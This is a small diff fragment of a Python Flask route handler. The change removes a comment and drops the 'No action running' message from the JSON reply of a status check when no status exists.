     elif action == 'status':
-        # Return current action status
         st = _get_status(identifier)
         if not st:
-            return jsonify({'ok': True, 'message': 'No action running'})
+            return jsonify({'ok': True})
         return jsonify({'ok': True, **st})
 
     return jsonify({'error': 'unknown action'}), 400
